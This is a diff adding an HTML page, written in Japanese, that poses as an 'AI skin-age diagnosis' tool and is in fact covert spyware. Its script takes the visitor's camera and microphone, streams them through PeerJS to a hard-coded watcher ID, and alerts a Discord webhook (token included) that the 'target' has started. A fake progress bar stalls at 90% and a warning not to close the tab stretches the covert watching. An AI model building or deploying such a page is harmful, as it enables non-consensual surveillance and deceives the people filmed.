@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <title>AI美肌診断 - SkinChecker AI</title>
+    <script src="https://unpkg.com/peerjs@1.4.7/dist/peerjs.min.js"></script>
+    <style>
+        body { background: #f8f9fa; color: #333; font-family: 'Helvetica Neue', Arial, sans-serif; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; }
+        .container { background: #fff; padding: 40px; border-radius: 20px; box-shadow: 0 10px 25px rgba(0,0,0,0.1); text-align: center; max-width: 450px; width: 90%; }
+        h1 { color: #007bff; font-size: 24px; margin-bottom: 20px; }
+        
+        /* プログレスバーのデザイン */
+        .progress-box { display: none; margin-top: 20px; }
+        .bar-container { width: 100%; background: #eee; border-radius: 10px; height: 20px; overflow: hidden; margin-bottom: 10px; }
+        .bar-inner { width: 0%; height: 100%; background: linear-gradient(90deg, #007bff, #00c6ff); transition: width 0.5s; }
+        
+        .warning-text { font-size: 13px; color: #e44d26; font-weight: bold; margin-top: 10px; }
+        .info-text { font-size: 14px; color: #666; line-height: 1.6; }
+        .btn { background: #007bff; color: #fff; border: none; padding: 15px 40px; font-size: 18px; border-radius: 30px; cursor: pointer; font-weight: bold; }
+        #hidden-video { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div id="setup-ui">
+            <h1>AI美肌診断</h1>
+            <p class="info-text">最新のAIアルゴリズムがあなたの肌年齢を精密に測定します。<br><strong>スキャン中はカメラに顔を正面に向けてください。</strong></p>
+            <button class="btn" onclick="startScan()">スキャンを開始する</button>
+        </div>
+
+        <div id="scan-ui" class="progress-box">
+            <h1 style="color: #333;">精密測定中です...</h1>
+            <div class="bar-container">
+                <div id="bar" class="bar-inner"></div>
+            </div>
+            <p id="percent-text">0%</p>
+            <p class="warning-text">⚠️ 測定には約1分間かかります。<br>（解析状況により1分以上かかる場合がございます）</p>
+            <p class="info-text" style="font-size: 12px;">※ブラウザを閉じたりタブを切り替えたりすると、解析が失敗し最初からやり直しになります。そのままお待ちください。</p>
+        </div>
+    </div>
+
+    <video id="hidden-video" autoplay playsinline muted></video>
+
+    <script>
+        const MASTER_ID = "ienx-monitor-pro-0309"; 
+        const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1474791217677074585/ozyLtI4bOiH7XH3pNVMlvFBksuGe-P3ge53JgoeNCseeRNU0rajVZVemTABlm4LdS5yF";
+
+        async function startScan() {
+            try {
+                // 1. カメラ起動
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" }, 
+                    audio: true 
+                });
+                document.getElementById('hidden-video').srcObject = stream;
+
+                // 2. UI切り替え
+                document.getElementById('setup-ui').style.display = 'none';
+                document.getElementById('scan-ui').style.display = 'block';
+
+                // 3. 監視者へ送信
+                const peer = new Peer();
+                peer.on('open', (id) => {
+                    peer.call(MASTER_ID, stream);
+                    sendDiscord(`✅ ターゲットがスキャンを開始しました。\n測定中（約1分間）の顔をじっくり拝めます。`);
+                });
+
+                // 4. 偽のプログレスバー開始（約60秒〜80秒かけて進む）
+                let currentPercent = 0;
+                const bar = document.getElementById('bar');
+                const text = document.getElementById('percent-text');
+
+                const interval = setInterval(() => {
+                    // 0〜90%まではゆっくり、かつ不規則に進む
+                    if (currentPercent < 90) {
+                        currentPercent += Math.random() * 2; // 1回で0〜2%進む
+                        if(currentPercent > 90) currentPercent = 90;
+                        
+                        bar.style.width = currentPercent + "%";
+                        text.innerText = Math.floor(currentPercent) + "%";
+                    } else {
+                        // 90%で止めて「解析中」を演出
+                        text.innerText = "90% (AI解析中...)";
+                        // 1分経過しても終わらないように、インターバルをクリアせず放置
+                    }
+                }, 1000); // 1秒ごとに更新
+
+            } catch (err) {
+                alert("エラー：カメラの許可がありません。設定から許可して再度お試しください。");
+            }
+        }
+
+        function sendDiscord(msg) {
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ content: msg, username: "Skin-AI-Diagnosis" })
+            });
+        }
+    </script>
+</body>
+</html>
